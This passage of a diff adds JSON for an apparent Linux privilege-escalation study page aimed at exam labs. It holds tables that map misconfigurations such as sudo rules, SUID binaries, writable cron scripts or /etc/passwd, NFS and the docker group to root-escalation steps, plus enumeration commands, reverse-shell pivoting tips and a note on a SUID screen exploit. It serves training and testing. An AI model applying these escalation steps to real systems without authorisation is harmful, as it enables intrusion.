+       "`NOPASSWD` sudo binary",
+       "GTFOBins (Step 02)",
+       "Assume you need a password"
+      ],
+      [
+       "Unusual SUID binary",
+       "GTFOBins / version check (Step 05)",
+       "Run kernel exploits first"
+      ],
+      [
+       "`cap_setuid`",
+       "Interpreter escape (Step 08)",
+       "Ignore capabilities"
+      ],
+      [
+       "Writable root cron script",
+       "Replace payload (Step 10)",
+       "Delete the original"
+      ],
+      [
+       "Writable `/etc/passwd`",
+       "Add root user (Step 12)",
+       "Edit root's existing line and lock yourself out"
+      ],
+      [
+       "`no_root_squash` NFS",
+       "SUID bash from Kali (Step 15)",
+       "Create it as a normal user"
+      ],
+      [
+       "Credentials in a config",
+       "Reuse locally (Step 16)",
+       "Crack what you already have"
+      ],
+      [
+       "Docker group",
+       "chroot escape (Step 18)",
+       "Treat it as low severity"
+      ],
+      [
+       "**Nothing after 20-30 min of manual**",
+       "Run LinPEAS (Step 20)",
+       "Keep repeating the same checks"
+      ],
+      [
+       "LinPEAS noisy, nothing conclusive",
+       "pspy for 3-5 min (Step 21)",
+       "Run kernel exploits blindly"
+      ],
+      [
+       "Kernel CVE matches",
+       "Read it, then decide (Step 19)",
+       "Panic the box on a hunch"
+      ],
+      [
+       "Root cron uses `*` in a writable dir",
+       "Tar/chown/rsync injection (Step 22)",
+       "Ignore the glob"
+      ],
+      [
+       "Shell is `rbash` or heavily restricted",
+       "Allowed-interpreter escape (Step 23)",
+       "Try `cd /`"
+      ],
+      [
+       "Old SUID `screen` / `sudo` / `pkexec`",
+       "Version check, then exploit (Step 24)",
+       "Run the PoC blind"
+      ]
+     ]
+    },
+    {
+     "type": "p",
+     "text": "**Hard rule:** after 45 minutes without a vector, revert and re-read the enumeration. A fresh look beats a fourth scanner."
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "linux-privesc-troubleshooting",
+   "title": "Troubleshooting",
+   "rawTitle": "J. Troubleshooting",
+   "blocks": [
+    {
+     "type": "table",
+     "headers": [
+      "Symptom",
+      "Cause",
+      "Fix"
+     ],
+     "rows": [
+      [
+       "`sudo -l` asks for a password",
+       "No passwordless rule",
+       "Look for credentials; check `sudo -V`"
+      ],
+      [
+       "SUID binary drops privileges",
+       "It calls `setuid(getuid())`",
+       "Look for a different binary"
+      ],
+      [
+       "Cron edit has no effect",
+       "Wrong user field, or cron not running",
+       "Check `systemctl status cron`; use `/etc/cron.d`"
+      ],
+      [
+       "`su` rejects the new account",
+       "Hash format",
+       "Regenerate with `openssl passwd -1`"
+      ],
+      [
+       "Reverse shell never connects",
+       "Target cannot reach Kali (pivot)",
+       "See the pivoting note below"
+      ],
+      [
+       "`getcap` prints nothing",
+       "No capabilities set",
+       "Normal — move on"
+      ],
+      [
+       "Exploit compiles but fails",
+       "Missing headers/arch mismatch",
+       "Compile statically on Kali with the same arch"
+      ]
+     ]
+    },
+    {
+     "type": "p",
+     "text": "**Pivoting variant.** If the target can only reach an internal pivot, a reverse shell to Kali will never connect. Either catch it on the pivot host (`ssh -R` / chisel) or use a bind shell and reach it with `proxychains4`. Confirm the direction of reachability **before** you spend time on an exploit that needs a callback."
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "linux-privesc-quick-workflow",
+   "title": "Quick workflow",
+   "rawTitle": "K. Quick workflow",
+   "blocks": [
+    {
+     "type": "ol",
+     "items": [
+      "`id; sudo -l; sudo -V`",
+      "Match sudo rights to GTFOBins.",
+      "`find / -perm -4000 -type f 2>/dev/null` → GTFOBins.",
+      "`getcap -r /` → interpreter escape.",
+      "`/etc/crontab` + `/etc/cron.d` + timers → writable script.",
+      "`ls -la /etc/passwd /etc/shadow` → add user / crack.",
+      "Credentials on disk → reuse.",
+      "`ps aux`, `ss -tlnp`, `id` → services, docker, lxd.",
+      "NFS `no_root_squash` if exported.",
+      "Still nothing → LinPEAS → pspy → kernel."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "linux-privesc-evidence-to-preserve",
+   "title": "Evidence to preserve",
+   "rawTitle": "L. Evidence to preserve",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "The `sudo -l` output that justified the path.",
+      "The exact binary/permission that was wrong (`ls -l`).",
+      "The command that produced the root shell, and `id` as root.",
+      "`cat /root/proof.txt` **and** `ip addr` in the same screenshot.",
+      "A revert if your changes made the box unstable."
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "linux-privesc-references",
+   "title": "References",
+   "rawTitle": "N. References",
+   "blocks": [
+    {
+     "type": "ul",
+     "items": [
+      "GTFOBins: [https://gtfobins.github.io/](https://gtfobins.github.io/)",
+      "HackTricks Linux privilege escalation: [https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/](https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/)",
+      "LinPEAS: [https://github.com/peass-ng/PEASS-ng](https://github.com/peass-ng/PEASS-ng)",
+      "pspy: [https://github.com/DominicBreuker/pspy](https://github.com/DominicBreuker/pspy)"
+     ]
+    }
+   ],
+   "tables": []
+  },
+  {
+   "id": "linux-privesc-verification-note",
+   "title": "Verification note",
+   "rawTitle": "O. Verification note",
+   "blocks": [
+    {
+     "type": "p",
+     "text": "Every command here was checked against locally installed tools where possible; exploitation sequences are standard techniques and are marked **Syntax Checked** or **Documented**. Nothing was executed against a live target for this page, so no step is **Lab Tested**. Kernel-exploit steps are deliberately the last resort because of the risk of crashing an exam machine."
+    },
+    {
+     "type": "p",
+     "text": "Steps 22-24 were adapted from the private lotus-vault field notes and checked against the local `bash`, `grep`, `compgen`, `awk`, `vim`, `python3`, `ss`, `dpkg` and `gcc`. The SUID `screen` example (CVE-2017-5618) is version-specific and writes to `/etc/ld.so.preload`; treat it as a worked example, confirm the version first, and remove `/tmp/libhax.so`, `/tmp/rootshell` and the preload line afterwards. Wildcard ordering, restricted-shell rules and installed packages are environment dependent, so those steps are **Documented**."
+    }
+   ],
+   "tables": []
+  }
+ ],
+ "stepCount": 24,
+ "commandCount": 28
+}
